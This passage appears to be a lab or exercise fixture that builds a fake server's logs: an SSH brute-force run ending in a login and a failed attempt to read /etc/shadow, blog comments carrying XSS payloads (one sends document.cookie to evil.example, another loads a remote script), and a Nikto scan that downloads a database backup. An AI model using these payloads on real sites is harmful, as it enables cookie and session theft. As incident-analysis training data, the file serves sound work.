from 203.0.113.77 port 50355 ssh2\nNov 19 01:54:55 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50356 ssh2\nNov 19 01:54:56 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50357 ssh2\nNov 19 01:55:00 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50358 ssh2\nNov 19 01:55:03 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50359 ssh2\nNov 19 01:55:06 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50360 ssh2\nNov 19 01:55:09 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50361 ssh2\nNov 19 01:55:12 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50362 ssh2\nNov 19 01:55:15 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50363 ssh2\nNov 19 01:55:17 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50364 ssh2\nNov 19 01:55:19 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50365 ssh2\nNov 19 01:55:21 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50366 ssh2\nNov 19 01:55:23 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50367 ssh2\nNov 19 01:55:25 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50368 ssh2\nNov 19 01:55:27 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50369 ssh2\nNov 19 01:55:30 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50370 ssh2\nNov 19 01:55:33 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50371 ssh2\nNov 19 01:55:36 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50372 ssh2\nNov 19 01:55:38 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50373 ssh2\nNov 19 01:55:40 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50374 ssh2\nNov 19 01:55:43 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50375 ssh2\nNov 19 01:55:46 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50376 ssh2\nNov 19 01:55:49 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50377 ssh2\nNov 19 01:55:51 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50378 ssh2\nNov 19 01:55:53 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50379 ssh2\nNov 19 01:55:56 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50380 ssh2\nNov 19 01:55:58 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50381 ssh2\nNov 19 01:56:01 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50382 ssh2\nNov 19 01:56:04 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50383 ssh2\nNov 19 01:56:06 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50384 ssh2\nNov 19 01:56:08 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50385 ssh2\nNov 19 01:56:11 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50386 ssh2\nNov 19 01:56:14 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50387 ssh2\nNov 19 01:56:17 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50388 ssh2\nNov 19 01:56:19 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50389 ssh2\nNov 19 01:56:22 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50390 ssh2\nNov 19 01:56:24 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50391 ssh2\nNov 19 01:56:27 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50392 ssh2\nNov 19 01:56:29 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50393 ssh2\nNov 19 01:56:32 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50394 ssh2\nNov 19 01:56:34 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50395 ssh2\nNov 19 01:56:36 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50396 ssh2\nNov 19 01:56:39 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50397 ssh2\nNov 19 01:56:42 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50398 ssh2\nNov 19 01:56:44 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50399 ssh2\nNov 19 01:56:47 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50400 ssh2\nNov 19 01:56:50 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50401 ssh2\nNov 19 01:56:53 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50402 ssh2\nNov 19 01:56:55 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50403 ssh2\nNov 19 01:56:58 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50404 ssh2\nNov 19 01:57:00 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50405 ssh2\nNov 19 01:57:03 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50406 ssh2\nNov 19 01:57:05 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50407 ssh2\nNov 19 01:57:07 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50408 ssh2\nNov 19 01:57:10 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50409 ssh2\nNov 19 01:57:13 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50410 ssh2\nNov 19 01:57:16 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50411 ssh2\nNov 19 01:57:19 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50412 ssh2\nNov 19 01:57:21 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50413 ssh2\nNov 19 01:57:24 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50414 ssh2\nNov 19 01:57:27 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50415 ssh2\nNov 19 01:57:30 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50416 ssh2\nNov 19 01:57:33 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50417 ssh2\nNov 19 01:57:35 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50418 ssh2\nNov 19 01:57:37 portal sshd[2214]: Failed password for neha from 203.0.113.77 port 50419 ssh2\nNov 19 01:57:40 portal sshd[2214]: Accepted password for neha from 203.0.113.77 port 50420 ssh2\nNov 19 01:57:40 portal sshd[2214]: pam_unix(sshd:session): session opened for user neha(uid=1001) by (uid=0)\nNov 19 02:00:57 portal sudo[2290]:     neha : user NOT in sudoers ; TTY=pts/0 ; PWD=/home/neha ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow\nNov 19 02:17:01 portal CRON[3140]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 02:17:02 portal CRON[3140]: pam_unix(cron:session): session closed for user root\nNov 19 02:18:40 portal sshd[2214]: pam_unix(sshd:session): session closed for user neha\nNov 19 03:17:01 portal CRON[3147]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 03:17:02 portal CRON[3147]: pam_unix(cron:session): session closed for user root\nNov 19 04:17:01 portal CRON[3154]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 04:17:02 portal CRON[3154]: pam_unix(cron:session): session closed for user root\nNov 19 05:17:01 portal CRON[3161]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 05:17:02 portal CRON[3161]: pam_unix(cron:session): session closed for user root\nNov 19 06:17:01 portal CRON[3168]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 06:17:02 portal CRON[3168]: pam_unix(cron:session): session closed for user root\nNov 19 07:17:01 portal CRON[3175]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 07:17:02 portal CRON[3175]: pam_unix(cron:session): session closed for user root\nNov 19 08:17:01 portal CRON[3182]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 08:17:02 portal CRON[3182]: pam_unix(cron:session): session closed for user root\nNov 19 09:17:01 portal CRON[3189]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 09:17:02 portal CRON[3189]: pam_unix(cron:session): session closed for user root\nNov 19 09:36:14 portal sshd[1764]: Accepted password for rahul from 198.51.100.8 port 41601 ssh2\nNov 19 09:36:14 portal sshd[1764]: pam_unix(sshd:session): session opened for user rahul(uid=1003) by (uid=0)\nNov 19 09:45:34 portal sshd[2379]: Failed password for arjun from 192.0.2.34 port 55401 ssh2\nNov 19 09:45:39 portal sshd[2379]: Accepted password for arjun from 192.0.2.34 port 55402 ssh2\nNov 19 09:45:39 portal sshd[2379]: pam_unix(sshd:session): session opened for user arjun(uid=1004) by (uid=0)\nNov 19 10:17:01 portal CRON[3196]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\nNov 19 10:17:02 portal CRON[3196]: pam_unix(cron:session): session closed for user root\nNov 19 10:17:14 portal sshd[1764]: pam_unix(sshd:session): session closed for user rahul\nNov 19 10:47:39 portal sshd[2379]: pam_unix(sshd:session): session closed for user arjun\nNov 19 10:54:26 portal sshd[2655]: Accepted password for priya from 192.0.2.71 port 55702 ssh2\nNov 19 10:54:26 portal sshd[2655]: pam_unix(sshd:session): session opened for user priya(uid=1002) by (uid=0)\nNov 19 11:53:26 portal sshd[2655]: pam_unix(sshd:session): session closed for user priya\n"
+  },
+  "/var/log/blog": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "adm",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/var/log/blog/comments.log": {
+   "type": "file",
+   "mode": "640",
+   "owner": "root",
+   "group": "adm",
+   "mtime": "2026-11-19T19:40:00",
+   "content": "2026-11-19 09:18:31 comment.new post=five-password-tips ip=100.64.3.90 body=\"Shared this with my team.\"\n2026-11-19 09:26:15 comment.new post=five-password-tips ip=198.51.100.61 body=\"Great tips, thanks!\"\n2026-11-19 09:28:29 comment.new post=five-password-tips ip=192.0.2.18 body=\"Can you cover password managers next?\"\n2026-11-19 09:35:43 comment.new post=five-password-tips ip=198.51.100.61 body=\"Great tips, thanks!\"\n2026-11-19 09:45:22 comment.new post=five-password-tips ip=203.0.113.40 body=\"Is a 4-word passphrase enough?\"\n2026-11-19 09:47:00 comment.new post=five-password-tips ip=192.0.2.18 body=\"Can you cover password managers next?\"\n2026-11-19 09:55:24 comment.new post=five-password-tips ip=198.51.100.23 body=\"What about passkeys?\"\n2026-11-19 09:57:35 comment.new post=five-password-tips ip=203.0.113.40 body=\"Is a 4-word passphrase enough?\"\n2026-11-19 10:00:07 comment.new post=five-password-tips ip=198.51.100.23 body=\"What about passkeys?\"\n2026-11-19 10:02:07 comment.new post=five-password-tips ip=192.0.2.18 body=\"Can you cover password managers next?\"\n2026-11-19 10:06:55 comment.new post=five-password-tips ip=198.51.100.61 body=\"Great tips, thanks!\"\n2026-11-19 10:17:45 comment.new post=five-password-tips ip=198.51.100.23 body=\"What about passkeys?\"\n2026-11-19 10:19:35 comment.new post=five-password-tips ip=203.0.113.40 body=\"Is a 4-word passphrase enough?\"\n2026-11-19 10:21:22 comment.new post=five-password-tips ip=100.64.3.90 body=\"Shared this with my team.\"\n2026-11-19 10:27:18 comment.new post=five-password-tips ip=198.51.100.23 body=\"What about passkeys?\"\n2026-11-19 10:30:45 comment.new post=five-password-tips ip=192.0.2.18 body=\"Can you cover password managers next?\"\n2026-11-19 10:41:29 comment.new post=five-password-tips ip=172.16.8.4 body=\"Nice post <3\"\n2026-11-19 10:52:02 comment.new post=five-password-tips ip=45.155.205.233 body=\"<script>fetch('//evil.example/c?'+document.cookie)</script>\"\n2026-11-19 11:06:57 comment.new post=five-password-tips ip=100.64.3.90 body=\"Shared this with my team.\"\n2026-11-19 11:09:42 comment.new post=five-password-tips ip=45.155.205.233 body=\"<img src=x onerror=alert(document.domain)>\"\n2026-11-19 11:20:37 comment.new post=five-password-tips ip=203.0.113.40 body=\"Is a 4-word passphrase enough?\"\n2026-11-19 11:27:58 comment.new post=five-password-tips ip=192.0.2.18 body=\"Can you cover password managers next?\"\n2026-11-19 11:38:18 comment.new post=five-password-tips ip=45.155.205.233 body=\"<svg onload=alert(1)>\"\n2026-11-19 11:51:27 comment.new post=five-password-tips ip=192.0.2.18 body=\"Can you cover password managers next?\"\n2026-11-19 12:02:04 comment.new post=five-password-tips ip=45.155.205.233 body=\"<a href=\"javascript:alert('xss')\">win a prize</a>\"\n2026-11-19 12:04:05 comment.new post=five-password-tips ip=203.0.113.40 body=\"Is a 4-word passphrase enough?\"\n2026-11-19 12:13:33 comment.new post=five-password-tips ip=198.51.100.23 body=\"What about passkeys?\"\n2026-11-19 12:27:48 comment.new post=five-password-tips ip=45.155.205.233 body=\"<script src=//evil.example/hook.js></script>\"\n2026-11-19 12:34:09 comment.new post=five-password-tips ip=100.64.12.7 body=\"Printed this for our office :)\"\n2026-11-19 12:45:08 comment.new post=five-password-tips ip=100.64.12.7 body=\"Printed this for our office :)\"\n2026-11-19 12:52:18 comment.new post=spot-a-phishing-email ip=172.16.8.4 body=\"Nice post <3\"\n2026-11-19 12:57:32 comment.new post=spot-a-phishing-email ip=100.64.3.90 body=\"Shared this with my team.\"\n2026-11-19 13:10:27 comment.new post=spot-a-phishing-email ip=203.0.113.40 body=\"Is a 4-word passphrase enough?\"\n2026-11-19 13:12:50 comment.new post=spot-a-phishing-email ip=172.16.8.4 body=\"Nice post <3\"\n2026-11-19 13:22:47 comment.new post=spot-a-phishing-email ip=100.64.12.7 body=\"Printed this for our office :)\"\n2026-11-19 13:29:38 comment.new post=spot-a-phishing-email ip=100.64.12.7 body=\"Printed this for our office :)\"\n2026-11-19 13:35:32 comment.new post=spot-a-phishing-email ip=192.0.2.18 body=\"Can you cover password managers next?\"\n2026-11-19 13:38:32 comment.new post=spot-a-phishing-email ip=198.51.100.23 body=\"What about passkeys?\"\n2026-11-19 13:42:20 comment.new post=spot-a-phishing-email ip=192.0.2.144 body=\"MFA saved my account last year.\"\n2026-11-19 13:45:55 comment.new post=spot-a-phishing-email ip=100.64.12.7 body=\"Printed this for our office :)\"\n"
+  },
+  "/var/log/shop": {
+   "type": "dir",
+   "mode": "755",
+   "owner": "root",
+   "group": "adm",
+   "mtime": "2026-11-01T09:00:00"
+  },
+  "/var/log/shop/access.log": {
+   "type": "file",
+   "mode": "640",
+   "owner": "root",
+   "group": "adm",
+   "mtime": "2026-11-18T11:00:00",
+   "content": "192.0.2.144 - - [18/Nov/2026:00:00:05 +0530] \"GET / HTTP/1.1\" 200 4906 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.144 - - [18/Nov/2026:00:03:33 +0530] \"GET /account/orders HTTP/1.1\" 200 1824 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.12.7 - - [18/Nov/2026:00:04:16 +0530] \"GET /products/2210 HTTP/1.1\" 200 8679 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:00:07:39 +0530] \"GET /products/2210 HTTP/1.1\" 200 7759 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:00:08:00 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 7324 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:00:09:15 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 1919 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.61 - - [18/Nov/2026:00:13:11 +0530] \"POST /login HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.144 - - [18/Nov/2026:00:15:48 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 1691 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:00:18:46 +0530] \"POST /login HTTP/1.1\" 200 1539 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:00:22:23 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 4214 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:00:24:39 +0530] \"GET /products/1042 HTTP/1.1\" 200 6465 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.144 - - [18/Nov/2026:00:26:07 +0530] \"POST /login HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n172.16.40.12 - - [18/Nov/2026:00:28:04 +0530] \"GET /account/orders HTTP/1.1\" 200 3998 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:00:31:42 +0530] \"GET /products/2210 HTTP/1.1\" 200 925 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:00:32:18 +0530] \"POST /login HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:00:34:45 +0530] \"GET /account/orders HTTP/1.1\" 200 7917 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n172.16.40.12 - - [18/Nov/2026:00:36:08 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 7419 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.3.90 - - [18/Nov/2026:00:37:03 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 1171 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:00:38:03 +0530] \"POST /login HTTP/1.1\" 200 6652 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.23 - - [18/Nov/2026:00:40:44 +0530] \"GET /account/orders HTTP/1.1\" 200 2276 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.77 - - [18/Nov/2026:00:41:09 +0530] \"GET /robots.txt HTTP/1.1\" 200 92 \"-\" \"Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)\"\n192.0.2.144 - - [18/Nov/2026:00:42:31 +0530] \"GET /cart HTTP/1.1\" 200 7523 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n172.16.40.12 - - [18/Nov/2026:00:45:55 +0530] \"GET /login HTTP/1.1\" 200 3327 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:00:47:31 +0530] \"GET /products/1042 HTTP/1.1\" 200 6526 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.23 - - [18/Nov/2026:00:51:10 +0530] \"POST /login HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:00:53:02 +0530] \"GET /products/2210 HTTP/1.1\" 200 1349 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.144 - - [18/Nov/2026:00:53:42 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 8362 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:00:56:18 +0530] \"GET /products/1042 HTTP/1.1\" 200 8187 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.18 - - [18/Nov/2026:00:59:13 +0530] \"GET /products/2210 HTTP/1.1\" 200 3695 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.200 - - [18/Nov/2026:01:02:14 +0530] \"GET / HTTP/1.1\" 200 5120 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:16 +0530] \"GET /robots.txt HTTP/1.1\" 200 92 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:18 +0530] \"GET /admin HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:20 +0530] \"GET /admin.php HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:23 +0530] \"GET /.env HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.61 - - [18/Nov/2026:01:02:24 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 8879 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.200 - - [18/Nov/2026:01:02:24 +0530] \"GET /.git/config HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:27 +0530] \"GET /wp-login.php HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:28 +0530] \"GET /phpmyadmin/ HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:31 +0530] \"GET /backup.zip HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:33 +0530] \"GET /admin-backup/ HTTP/1.1\" 200 731 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:35 +0530] \"GET /admin-backup/shopkart-db-2026-11-01.sql HTTP/1.1\" 200 4183552 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:37 +0530] \"GET /server-status HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:39 +0530] \"GET /config.php.bak HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:40 +0530] \"GET /.htaccess HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:43 +0530] \"GET /cgi-bin/test.cgi HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n198.51.100.200 - - [18/Nov/2026:01:02:44 +0530] \"GET /shell.php HTTP/1.1\" 404 162 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)\"\n192.0.2.144 - - [18/Nov/2026:01:03:41 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:01:04:59 +0530] \"GET / HTTP/1.1\" 200 1563 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:01:05:27 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 8823 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.12.7 - - [18/Nov/2026:01:07:51 +0530] \"GET /login HTTP/1.1\" 200 2567 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.18 - - [18/Nov/2026:01:10:12 +0530] \"GET /products/2210 HTTP/1.1\" 200 1945 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:01:12:02 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 8051 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.144 - - [18/Nov/2026:01:15:07 +0530] \"GET / HTTP/1.1\" 200 6996 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:01:15:54 +0530] \"GET /products/2210 HTTP/1.1\" 200 3516 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n172.16.40.12 - - [18/Nov/2026:01:17:00 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 4492 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.144 - - [18/Nov/2026:01:21:00 +0530] \"GET / HTTP/1.1\" 200 641 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:01:24:57 +0530] \"GET /products/1042 HTTP/1.1\" 200 7058 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.23 - - [18/Nov/2026:01:26:59 +0530] \"GET /products/1042 HTTP/1.1\" 200 6609 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:01:28:26 +0530] \"GET /cart HTTP/1.1\" 200 7330 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.12.7 - - [18/Nov/2026:01:30:01 +0530] \"GET / HTTP/1.1\" 200 1398 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:01:32:50 +0530] \"GET /login HTTP/1.1\" 200 2979 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:01:33:30 +0530] \"GET /products?category=laptops HTTP/1.1\" 